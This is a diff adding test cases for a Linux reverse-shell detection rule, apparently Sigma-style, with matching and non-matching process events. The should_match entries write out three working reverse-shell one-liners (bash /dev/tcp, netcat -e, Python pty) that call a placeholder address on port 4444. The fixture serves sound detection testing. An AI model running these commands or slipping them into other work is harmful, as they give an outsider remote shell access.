@@ -1,0 +1,23 @@
+rule: rules/linux/process_creation/proc_creation_lnx_reverse_shell.yml
+should_match:
+    - description: Bash /dev/tcp reverse shell
+      event:
+          Image: '/usr/bin/bash'
+          CommandLine: 'bash -c bash -i >& /dev/tcp/203.0.113.10/4444 0>&1'
+    - description: Netcat with -e
+      event:
+          Image: '/usr/bin/nc.traditional'
+          CommandLine: 'nc.traditional 203.0.113.10 4444 -e /bin/sh'
+    - description: Python PTY reverse shell
+      event:
+          Image: '/usr/bin/python3'
+          CommandLine: 'python3 -c import socket,os,pty;s=socket.socket();s.connect(("203.0.113.10",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn("/bin/bash")'
+should_not_match:
+    - description: Netcat port check
+      event:
+          Image: '/usr/bin/nc'
+          CommandLine: 'nc -zv db01 5432'
+    - description: Regular bash script
+      event:
+          Image: '/usr/bin/bash'
+          CommandLine: 'bash /opt/backup/run.sh'
